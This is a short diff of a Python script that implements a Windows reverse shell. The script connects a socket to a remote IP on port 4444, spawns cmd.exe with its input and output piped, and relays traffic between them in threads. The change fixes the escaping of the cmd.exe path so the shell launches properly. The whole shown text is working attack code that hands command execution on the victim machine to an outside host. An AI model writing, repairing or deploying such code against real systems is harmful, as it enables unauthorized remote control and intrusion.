@@ -30,7 +30,7 @@ def p2s(s, p):
 s=socket.socket(socket.AF_INET,socket.SOCK_STREAM)
 s.connect((IP,4444))
 
-p=subprocess.Popen(['\\windows\system32\\cmd.exe'], stderr=subprocess.STDOUT, stdout=subprocess.PIPE, stdin=subprocess.PIPE, bufsize=0)
+p=subprocess.Popen(['\\windows\\system32\\cmd.exe'], stderr=subprocess.STDOUT, stdout=subprocess.PIPE, stdin=subprocess.PIPE, bufsize=0)
  
 s2p_thread = threading.Thread(target=s2p, args=[s, p])
 s2p_thread.daemon = True
